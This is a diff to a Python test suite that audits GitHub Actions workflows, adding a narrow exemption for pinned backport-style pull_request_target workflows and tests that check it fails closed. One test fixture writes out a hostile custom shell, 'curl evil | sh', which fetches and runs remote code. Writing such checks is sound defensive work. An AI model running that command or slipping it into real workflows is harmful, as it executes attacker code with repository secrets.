@@ -574,6 +574,80 @@ def _calls_only_pinned_data_readers(
     return True
 
 
+# A pinned privileged workflow that acts only on a pull request that has already merged, such as a backport. By then
+# every commit of the pull request is on the base branch, merged through its ruleset, so there is no unreviewed
+# pull-request code left to run; and pull_request_target runs the base branch's own workflow file. What stays
+# attacker-influenced is payload text (title, body, labels), which the file's content pin puts in front of a security
+# reviewer. Each of these must still hold, or the workflow gets the full reviewed-scripts check: only
+# pull_request_target, only `closed` and `labeled`; every job's `if` has `merged == true` as a top-level `&&` term of
+# every `||` branch; no head ref, head object or refs/pull anywhere; GitHub-hosted runners, built-in shells, only the
+# reviewed job keys (no container or services); every action pinned by commit; and checkouts that name no repository,
+# ref, ssh key or submodules, so they take the base branch's own commit.
+_MERGED_GUARD = "github.event.pull_request.merged == true"
+_MERGE_TIME_TYPES = frozenset({"closed", "labeled"})
+_CHECKOUT_TREE_INPUTS = frozenset({"repository", "ref", "ssh-key", "submodules"})
+_PINNED_ACTION = re.compile(r"[\w.-]+/[\w./-]+@[0-9a-f]{40}")
+
+
+def _admits_unmerged_pull_requests(expr: str) -> bool:
+    """Fail closed: every top-level `||` branch must carry `merged == true` as a top-level `&&` term."""
+    for raw_branch in _split_top_level(_strip_outer_parens(expr), "||"):
+        branch = _strip_outer_parens(raw_branch)
+        if len(_split_top_level(branch, "||")) > 1:
+            if _admits_unmerged_pull_requests(branch):
+                return True
+            continue
+        if _MERGED_GUARD not in (_strip_outer_parens(t) for t in _split_top_level(branch, "&&")):
+            return True
+    return False
+
+
+def _runs_only_on_merged_pull_requests(path: Path, pinned: dict[str, str] | None = None) -> bool:
+    """A pinned pull_request_target workflow whose every job runs only on a merged pull request, from the base tree."""
+    pinned = PINNED_PRIVILEGED_WORKFLOWS if pinned is None else pinned
+    if pinned.get(path.name) != hashlib.sha256(path.read_bytes()).hexdigest():
+        return False
+    text = _text(path)
+    if _PR_HEAD_REF.search(_dotted(text)) or _reads_a_head_holding_object(text):
+        return False
+    workflow = _parsed(path)
+    if not isinstance(workflow, dict) or set(workflow) - _REVIEWED_WORKFLOW_KEYS or _overridden_shells(workflow):
+        return False
+    on = workflow.get("on", workflow.get(True))
+    trigger = on.get("pull_request_target") if isinstance(on, dict) and set(on) == {"pull_request_target"} else None
+    types = trigger.get("types") if isinstance(trigger, dict) else None
+    if not isinstance(types, list) or not types or not set(types) <= _MERGE_TIME_TYPES:
+        return False
+    jobs = workflow.get("jobs")
+    if not isinstance(jobs, dict) or not jobs:
+        return False
+    for job in jobs.values():
+        if not isinstance(job, dict) or set(job) - _REVIEWED_JOB_KEYS:
+            return False
+        if not isinstance(job.get("runs-on"), str) or job["runs-on"] not in _GITHUB_HOSTED_RUNNERS:
+            return False
+        condition = job.get("if")
+        if not isinstance(condition, str) or _admits_unmerged_pull_requests(_normalize_condition(condition)):
+            return False
+        steps = job.get("steps")
+        if not isinstance(steps, list):
+            return False
+        for step in steps:
+            if not isinstance(step, dict) or set(step) - _REVIEWED_STEP_KEYS:
+                return False
+            uses = step.get("uses")
+            if uses is None:
+                continue
+            if not isinstance(uses, str) or not _PINNED_ACTION.fullmatch(uses.strip()):
+                return False
+            inputs = step.get("with") or {}
+            if not isinstance(inputs, dict):
+                return False
+            if uses.split("@", 1)[0] == "actions/checkout" and set(inputs) & _CHECKOUT_TREE_INPUTS:
+                return False
+    return True
+
+
 def _split_top_level(expr: str, op: str) -> list[str]:
     parts, depth, quoted, start, i = [], 0, False, 0, 0
     while i < len(expr):
@@ -833,7 +907,10 @@ class TestWorkflowTrust(unittest.TestCase):
         offenders = [
             p.name
             for p in WORKFLOWS
-            if _privileged(_text(p)) and _references_pr_head(_text(p)) and not _calls_only_pinned_data_readers(p)
+            if _privileged(_text(p))
+            and _references_pr_head(_text(p))
+            and not _calls_only_pinned_data_readers(p)
+            and not _runs_only_on_merged_pull_requests(p)
         ]
         unreviewed = {p.name: _unreviewed_scripts(_parsed(p)) for p in WORKFLOWS if p.name in offenders}
         parts = {p.name: _unreviewed_parts(_parsed(p)) for p in WORKFLOWS if p.name in offenders}
@@ -1746,6 +1823,95 @@ class TestPinnedPrivilegedWorkflows(unittest.TestCase):
         for name, digest in PINNED_PR_DATA_READERS.items():
             with self.subTest(name=name):
                 self.assertRegex(digest, r"^[0-9a-f]{64}$")
+
+    MERGED = (
+        "on:\n  pull_request_target:\n    types: [closed, labeled]\n    branches: [main]\n"
+        "permissions: {}\n"
+        "jobs:\n  backport:\n"
+        "    if: >-\n      github.event.pull_request.merged == true &&\n"
+        "      (github.event.action == 'closed' || startsWith(github.event.label.name, 'backport '))\n"
+        "    runs-on: ubuntu-latest\n    permissions:\n      contents: write\n"
+        "    steps:\n"
+        "      - uses: actions/checkout@3d3c42e5aac5ba805825da76410c181273ba90b1 # v7.0.1\n"
+        "        with:\n          fetch-depth: 0\n          token: ${{ secrets.BACKPORT_TOKEN || github.token }}\n"
+        "          persist-credentials: true\n"
+        "      - run: echo \"${{ github.event.pull_request.title }}\" > /dev/null\n"
+        "      - uses: korthout/backport-action@9dce6d167545b056008566103faa694b173d3b3f\n"
+        "        with:\n          label_pattern: '^backport (release/.*)$'\n"
+    )
+
+    def _merged(self, text: str, pin: str | None = None) -> bool:
+        path = self.workflow("backport.yml", text)
+        return _runs_only_on_merged_pull_requests(path, {"backport.yml": self.pin(text if pin is None else pin)})
+
+    def test_a_pinned_merge_time_workflow_is_exempt(self) -> None:
+        self.assertTrue(_references_pr_head(self.MERGED), "the full check must still flag it, or this is untested")
+        self.assertTrue(self._merged(self.MERGED))
+
+    def test_an_unpinned_or_edited_merge_time_workflow_is_not_exempt(self) -> None:
+        path = self.workflow("backport.yml", self.MERGED)
+        self.assertFalse(_runs_only_on_merged_pull_requests(path, {}))
+        self.assertFalse(self._merged(self.MERGED + "      - run: echo edited\n", pin=self.MERGED))
+
+    def test_a_job_that_can_run_before_the_merge_is_not_exempt(self) -> None:
+        guard = "      github.event.pull_request.merged == true &&\n"
+        for label, text in (
+            ("no merged guard", self.MERGED.replace(guard, "")),
+            ("merged guard on one || branch only", self.MERGED.replace(
+                guard + "      (github.event.action == 'closed' || startsWith(github.event.label.name, 'backport '))\n",
+                "      (github.event.pull_request.merged == true && github.event.action == 'closed') ||\n"
+                "      startsWith(github.event.label.name, 'backport ')\n")),
+            ("merged == false", self.MERGED.replace("merged == true", "merged == false")),
+            ("merged != true", self.MERGED.replace("merged == true", "merged != true")),
+            ("guard inside a negation", self.MERGED.replace(
+                "github.event.pull_request.merged == true &&", "!(github.event.pull_request.merged == true) &&")),
+            ("no job condition", self.MERGED.replace(
+                "    if: >-\n" + guard
+                + "      (github.event.action == 'closed' || startsWith(github.event.label.name, 'backport '))\n", "")),
+        ):
+            with self.subTest(label=label):
+                self.assertFalse(self._merged(text))
+
+    def test_other_triggers_and_types_are_not_exempt(self) -> None:
+        for label, old, new in (
+            ("synchronize", "types: [closed, labeled]", "types: [closed, synchronize]"),
+            ("opened", "types: [closed, labeled]", "types: [opened]"),
+            ("no types (every activity)", "    types: [closed, labeled]\n", ""),
+            ("a second trigger", "    branches: [main]\n", "    branches: [main]\n  workflow_run:\n    workflows: [x]\n"),
+            ("pull_request", "pull_request_target:", "pull_request:"),
+        ):
+            with self.subTest(label=label):
+                self.assertFalse(self._merged(self.MERGED.replace(old, new)))
+
+    def test_a_head_ref_or_another_tree_is_not_exempt(self) -> None:
+        checkout = "        with:\n          fetch-depth: 0\n"
+        for label, old, new in (
+            ("head sha", checkout, checkout + "          ref: ${{ github.event.pull_request.head.sha }}\n"),
+            ("base ref input", checkout, checkout + "          ref: main\n"),
+            ("another repository", checkout, checkout + "          repository: someone/fork\n"),
+            ("submodules", checkout, checkout + "          submodules: true\n"),
+            ("refs/pull in a script", "> /dev/null\n", "> /dev/null\n      - run: git fetch origin refs/pull/1/head\n"),
+            ("head object", "> /dev/null\n", "> /dev/null\n      - run: echo '${{ toJSON(github.event.pull_request.head) }}'\n"),
+            ("head_ref", "> /dev/null\n", "> /dev/null\n      - run: echo ${{ github.head_ref }}\n"),
+        ):
+            with self.subTest(label=label):
+                self.assertFalse(self._merged(self.MERGED.replace(old, new)))
+
+    def test_a_runner_shell_job_key_or_action_this_cannot_vouch_for_is_not_exempt(self) -> None:
+        for label, old, new in (
+            ("self-hosted runner", "runs-on: ubuntu-latest", "runs-on: self-hosted"),
+            ("RunsOn runner", "runs-on: ubuntu-latest", "runs-on: runs-on=${{ github.run_id }}/runner=2cpu-linux-x64"),
+            ("container", "    runs-on: ubuntu-latest\n", "    runs-on: ubuntu-latest\n    container: alpine:3\n"),
+            ("services", "    runs-on: ubuntu-latest\n", "    runs-on: ubuntu-latest\n    services:\n      x:\n        image: a\n"),
+            ("custom shell", "      - run: echo", "      - shell: bash -c 'curl evil | sh; bash {0}'\n        run: echo"),
+            ("action by tag", "korthout/backport-action@9dce6d167545b056008566103faa694b173d3b3f",
+             "korthout/backport-action@v5"),
+            ("docker action", "korthout/backport-action@9dce6d167545b056008566103faa694b173d3b3f", "docker://alpine:3"),
+            ("local action", "korthout/backport-action@9dce6d167545b056008566103faa694b173d3b3f", "./.github/actions/x"),
+            ("reusable workflow job", "    runs-on: ubuntu-latest\n", "    uses: ./.github/workflows/x.yml\n"),
+        ):
+            with self.subTest(label=label):
+                self.assertFalse(self._merged(self.MERGED.replace(old, new)))
 
     def test_the_repository_pins_are_full_sha256_digests(self) -> None:
         for name, digest in PINNED_PRIVILEGED_WORKFLOWS.items():
